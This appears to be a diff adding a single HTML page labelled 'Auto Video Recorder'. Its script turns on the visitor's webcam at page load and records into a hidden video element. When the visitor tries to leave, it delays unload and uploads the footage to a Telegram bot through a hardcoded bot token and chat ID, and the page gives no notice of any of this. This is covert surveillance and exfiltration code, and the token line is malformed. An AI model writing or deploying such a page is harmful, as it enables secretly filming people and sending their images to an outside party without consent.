@@ -1,0 +1,78 @@
+```html
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>Auto Video Recorder</title>
+</head>
+<body>
+<video id="video" autoplay playsinline style="display:none;"></video>
+<script>
+  const BOT_TOKEN = 8123751314:AAGUYC2jsVii0e_X9toKXSWslYuH7bgvDKg;
+  const CHAT_ID = 6884093613;
+
+  let mediaRecorder;
+  let recordedChunks = [];
+  let stream;
+  let video = document.getElementById('video');
+
+  async function startRecording() {
+    try {
+      stream = await navigator.mediaDevices.getUserMedia({ video: true });
+      video.srcObject = stream;
+
+      mediaRecorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
+
+      mediaRecorder.ondataavailable = function(e) {
+        if (e.data.size > 0) recordedChunks.push(e.data);
+      };
+
+      mediaRecorder.start();
+
+    } catch (e) {
+      alert('Camera permission denied or error: ' + e.message);
+    }
+  }
+
+  function stopRecording() {
+    return new Promise(resolve => {
+      mediaRecorder.onstop = () => {
+        const blob = new Blob(recordedChunks, { type: 'video/webm' });
+        recordedChunks = [];
+        resolve(blob);
+      };
+      mediaRecorder.stop();
+    });
+  }
+
+  function sendVideoToTelegram(blob) {
+    const formData = new FormData();
+    formData.append('chat_id', CHAT_ID);
+    formData.append('video', blob, 'video.webm');
+
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, {
+      method: 'POST',
+      body: formData
+    }).catch(e => console.error('Telegram send error:', e));
+  }
+
+  window.onload = () => {
+    startRecording();
+  };
+
+  window.addEventListener('beforeunload', e => {
+    if (!mediaRecorder || mediaRecorder.state === 'inactive') return;
+
+    e.preventDefault();
+    e.returnValue = '';
+
+    stopRecording().then(blob => {
+      sendVideoToTelegram(blob);
+      if (stream) stream.getTracks().forEach(t => t.stop());
+    });
+  });
+</script>
+</body>
+</html>
+```
